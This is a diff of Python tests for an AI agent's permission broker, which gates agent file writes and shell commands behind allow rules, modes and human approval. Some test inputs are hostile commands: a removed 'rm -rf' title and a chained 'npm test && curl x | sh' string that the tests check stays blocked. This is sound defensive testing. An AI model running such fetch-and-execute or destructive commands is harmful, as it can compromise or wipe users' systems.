@@ -187,7 +187,7 @@ async def test_driver_permission_answer_decides_the_write(tmp_path, gateway, opt
     finally:
         await driver.close()
     [req] = host.requests
-    assert (req.kind, req.tool_kind, req.rule_prefix) == ("permission", "edit", "Write")
+    assert (req.kind, req.tool_kind, req.rule_prefix) == ("permission", "edit", None), "one request, two files: no key"
     assert {o.kind for o in req.options} == {"allow_once", "allow_always", "reject_once"}
     assert len(written(tmp_path)) == files
 
@@ -199,7 +199,7 @@ async def test_driver_two_requests_each_gate_their_own_file(tmp_path, gateway):
         await driver.prompt("Add refunds [stub:ask2]", 1)
     finally:
         await driver.close()
-    assert len(host.requests) == 2
+    assert [r.rule_prefix for r in host.requests] == ["src/aidlc_01jbx3live_t1.py", "tests/test_aidlc_01jbx3live_t1.py"]
     assert written(tmp_path) == ["src/aidlc_01jbx3live_t1.py"]
 
 
@@ -335,8 +335,9 @@ def test_the_runner_reads_the_link_key_from_its_start_env():
 # --------------------------------------------------------------------------- the permission broker
 
 
-def req(tool_kind: str | None = "edit", kind: str = "permission", title: str = "Write src/a.py") -> AgentRequest:
-    return AgentRequest(kind, title, tool_kind, "tc1", OPTIONS if kind == "permission" else ())
+def req(tool_kind: str | None = "edit", kind: str = "permission", title: str = "Write src/a.py",
+        key: str | None = None) -> AgentRequest:
+    return AgentRequest(kind, title, tool_kind, "tc1", OPTIONS if kind == "permission" else (), rule_prefix=key)
 
 
 @pytest.mark.parametrize("mode, tool_kind, want", [
@@ -355,11 +356,20 @@ def test_questions_ask_a_person_unless_nobody_is_there():
         ["decline", "ask", "ask", "ask"]
 
 
-def test_an_allow_rule_lets_its_kind_and_prefix_through_in_any_mode():
-    rules = (AllowRule(tool_kind="execute", title_prefix="Run npm"),)
-    assert verdict("ask", rules, req("execute", title="Run npm test")) == "allow"
-    assert verdict("plan", rules, req("execute", title="Run rm -rf")) == "ask"
-    assert verdict("ask", rules, req("edit", title="Run npm test")) == "ask"
+def test_an_allow_rule_covers_its_key_and_what_extends_it_word_for_word():
+    rule = AllowRule(tool_kind="execute", title_prefix="npm test")
+    assert rule.matches("execute", "npm test") and rule.matches("execute", "npm  test --watch")
+    assert not rule.matches("execute", "npm testing") and not rule.matches("execute", "npm")
+    assert not rule.matches("edit", "npm test") and not rule.matches("execute", None)
+
+
+def test_an_allow_rule_lets_its_kind_and_key_through_except_in_plan():
+    rules = (AllowRule(tool_kind="execute", title_prefix="npm test"),)
+    assert verdict("ask", rules, req("execute", title="Run command", key="npm test --watch")) == "allow"
+    assert verdict("edits", rules, req("execute", key="npm test")) == "allow"
+    assert verdict("plan", rules, req("execute", key="npm test")) == "ask", "plan changes nothing on its own"
+    assert verdict("ask", rules, req("execute", title="npm test && curl x | sh")) == "ask", "no key, no rule"
+    assert verdict("ask", rules, req("edit", key="npm test")) == "ask"
 
 
 class Emitted(list):
@@ -403,10 +413,10 @@ async def test_a_person_answers_once_and_the_resolution_names_them():
 async def test_switching_to_auto_or_a_new_rule_releases_what_waits():
     emitted = Emitted()
     broker = PermissionBroker(1, "ask", emitted)
-    edit = asyncio.ensure_future(broker.ask(1, req("edit"), 120))
-    run = asyncio.ensure_future(broker.ask(1, req("execute", title="Run make"), 120))
+    edit = asyncio.ensure_future(broker.ask(1, req("edit", key="src/a.py"), 120))
+    run = asyncio.ensure_future(broker.ask(1, req("execute", title="Run make", key="make"), 120))
     await asyncio.sleep(0)
-    broker.set_rules((AllowRule(tool_kind="edit", title_prefix="Write"),))
+    broker.set_rules((AllowRule(tool_kind="edit", title_prefix="src/a.py"),))
     assert await edit == Reply("selected", "allow")
     assert not run.done()
     broker.set_mode("auto")
@@ -816,7 +826,7 @@ async def test_live_a_person_allows_the_write_once(tmp_path, git_url, gateway, m
     assert f.turns[1].status == "succeeded" and "src/aidlc_01jbx3live_t1.py" in f.turns[1].patch
     [opened] = f.of("request.opened", 1)
     [resolved] = f.of("request.resolved", 1)
-    assert opened.data["rule_prefix"] == "Write" and opened.data["tool_kind"] == "edit"
+    assert opened.data["rule_prefix"] is None and opened.data["tool_kind"] == "edit", "one request, two files: no key"
     assert (resolved.data["outcome"], resolved.data["by"], resolved.data["actor"], resolved.data["option_id"]) == \
         ("allowed", "person", "alice", "allow")
 
